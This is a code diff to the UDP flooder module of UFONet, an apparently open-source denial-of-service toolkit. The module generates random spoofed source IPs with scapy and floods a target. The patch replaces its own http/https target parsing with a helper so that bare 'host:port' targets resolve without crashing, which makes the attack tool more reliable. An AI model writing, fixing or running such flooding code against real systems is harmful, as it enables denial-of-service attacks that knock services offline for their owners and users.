@@ -21,6 +21,7 @@ except ImportError:
     from scapy.all import *
 
 # UFONet UDP flooder (UFOUDP)
+from core.net import target_host_port
 def randIP():
     ip = ".".join(map(str, (random.randint(0,255)for _ in range(4))))
     return ip
@@ -53,12 +54,9 @@ def ufoudpize(ip, sport, rounds):
 class UFOUDP(object):
     def attacking(self, target, rounds):
         print("[Info] [AI] UDP (UFOUDP) is ready to fire: [" , rounds, "positron rays ]")
-        if target.startswith('http://'):
-            target = target.replace('http://','')
-            sport = 80
-        elif target.startswith('https://'):
-            target = target.replace('https://','')
-            sport = 443
+        # scheme/path/userinfo stripped and the port defaulted here, so a
+        # bare 'host:port' works instead of dying on UnboundLocalError
+        target, sport = target_host_port(target)
         try:
             ip = socket.gethostbyname(target)
         except (OSError, socket.error, ssl.SSLError):
